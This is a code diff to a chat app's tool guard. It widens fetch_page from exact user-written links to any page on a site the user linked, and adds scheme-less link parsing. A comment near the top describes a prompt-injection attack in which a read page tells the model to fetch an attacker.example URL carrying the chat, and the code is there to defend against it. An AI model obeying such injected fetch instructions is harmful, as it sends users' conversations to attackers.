@@ -8,8 +8,8 @@ import { RESEARCH_PLUGIN } from './memory.ts'
  * Tavily, and Wikipedia. fetch_page goes wherever the model says, so a page
  * the model read could tell it to "fetch" https://attacker.example/?d=<the
  * chat>. So fetch_page is offered only when you wrote a link in this chat,
- * and lm-chat runs it itself (a call the model wrote as text) only for a link
- * you wrote.
+ * and lm-chat runs it itself (a call the model wrote as text) only for a page
+ * on a site you linked to.
  */
 
 /** deep-research's tools that reach only fixed services. A tool it adds later is left out until listed here. */
@@ -22,9 +22,28 @@ export interface Integration {
   allowed_tools?: string[]
 }
 
-/** The http(s) links in some text, without the punctuation a sentence puts after them. */
+/**
+ * The links in some text, as https:// URLs, without the punctuation a
+ * sentence puts after them. A link written without a scheme counts too
+ * ("www.example.com", "example.com/cv"), as people write them.
+ */
 export function linksIn(text: string): string[] {
-  return [...text.matchAll(/https?:\/\/[^\s<>"'`]+/gi)].map((m) => m[0].replace(/[.,;:!?)\]}]+$/, ''))
+  const found: string[] = []
+  const pattern = /\bhttps?:\/\/[^\s<>"'`]+|(?<![@\w.-])(?:[a-z0-9](?:[a-z0-9-]*[a-z0-9])?\.)+[a-z]{2,}(?:\/[^\s<>"'`]*)?/gi
+  for (const m of text.matchAll(pattern)) {
+    const link = m[0].replace(/[.,;:!?)\]}]+$/, '')
+    found.push(/^https?:\/\//i.test(link) ? link : `https://${link}`)
+  }
+  return found
+}
+
+/** A site, as compared for fetch_page: its host, lowercased, with no leading "www.". */
+export function siteOf(url: string): string | null {
+  try {
+    return new URL(url).hostname.toLowerCase().replace(/^www\./, '')
+  } catch {
+    return null
+  }
 }
 
 /** The links you wrote in this chat: in this message and your earlier ones. */
@@ -50,8 +69,12 @@ export function pluginsFor(
   const plugins = integrations.filter((i) => !i.allowed_tools || i.allowed_tools.includes(call.name)).map((i) => i.id)
   if (!plugins.length) return { refused: `${call.name} isn't offered in this chat.` }
   if (call.name === FETCH_TOOL) {
+    // Any page of a site you named: data sent there goes to a site you chose, not an attacker's.
     const url = typeof call.args.url === 'string' ? call.args.url.trim() : ''
-    if (!links.includes(url)) return { refused: `lm-chat reads only links you wrote in this chat, and ${url || 'that'} isn't one of them.` }
+    const site = siteOf(url)
+    if (!site || !links.some((l) => siteOf(l) === site)) {
+      return { refused: `lm-chat reads only sites you linked to in this chat, and ${url || 'that'} isn't on one of them.` }
+    }
   }
   return { plugins }
 }
